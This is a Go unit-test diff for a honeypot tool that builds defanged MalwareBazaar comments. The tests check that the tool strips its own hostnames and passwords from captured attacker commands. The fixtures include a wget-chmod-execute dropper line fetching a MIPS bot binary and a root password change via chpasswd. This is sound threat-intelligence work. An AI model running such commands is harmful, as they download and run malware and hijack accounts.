@@ -241,3 +241,38 @@ func TestBazaarStatusText(t *testing.T) {
 		t.Error("unbekannter Status")
 	}
 }
+
+// Kommentar für MalwareBazaar: Zusammenhang, entschärfte Adresse, keine eigenen Marken, Länge begrenzt.
+func TestBazaarComment(t *testing.T) {
+	si := SampleInfo{Type: "ELF 32-bit", Arch: "MIPS", Static: true, Packed: "UPX"}
+	c := bazaarCtx{First: time.Date(2026, 12, 12, 8, 12, 0, 0, time.UTC), Last: time.Date(2026, 12, 12, 9, 40, 0, 0, time.UTC),
+		Attacks: 7, Sources: 3, Services: []string{"ssh", "telnet"}, Command: "cd /tmp; wget http://198.51.100.20/bins/sora.mips -O x; chmod +x x; ./x"}
+	s := bazaarComment(si, "http://198.51.100.20/bins/sora.mips", c, []string{"nas-backup01"})
+	t.Log(s)
+	for _, want := range []string{"hxxp://198[.]51[.]100[.]20/bins/sora.mips", "2026-12-12 08:12 to 2026-12-12 09:40 UTC", "7 attack event(s) from 3 source(s) via SSH, Telnet", "Dropper command: cd /tmp", "MIPS", "packed with UPX"} {
+		if !strings.Contains(s, want) {
+			t.Errorf("fehlt %q", want)
+		}
+	}
+	c3 := c
+	c3.Command += " nas-backup01" // Befehl mit eigener Marke fällt ganz weg
+	if s3 := bazaarComment(si, "", c3, []string{"nas-backup01"}); strings.Contains(s3, "nas-backup01") || strings.Contains(s3, "Dropper") {
+		t.Errorf("Befehl mit eigener Marke: %s", s3)
+	}
+	if strings.Contains(s, "nas-backup01") || len(s) > bazaarCommentMax+1 {
+		t.Errorf("Marke oder Länge: %s", s)
+	}
+	// Audit: eigene IP oder Domain in Adresse und Befehl darf auch entschärft nicht hinaus
+	c2 := c
+	c2.Command = "wget http://honeypot.example.org:8080/x; wget http://203.0.113.77/y"
+	s2 := bazaarComment(si, "http://203.0.113.77/y", c2, []string{"203.0.113.77", "honeypot.example.org"})
+	for _, bad := range []string{"203", "honeypot[.]example", "honeypot.example"} {
+		if strings.Contains(s2, bad) {
+			t.Errorf("eigene Marke %q im Kommentar: %s", bad, s2)
+		}
+	}
+	c.Command = "echo 'root:geheim' | chpasswd; wget http://x.example/a"
+	if s := bazaarComment(si, "", c, nil); strings.Contains(s, "geheim") {
+		t.Errorf("Passwort im Kommentar: %s", s)
+	}
+}
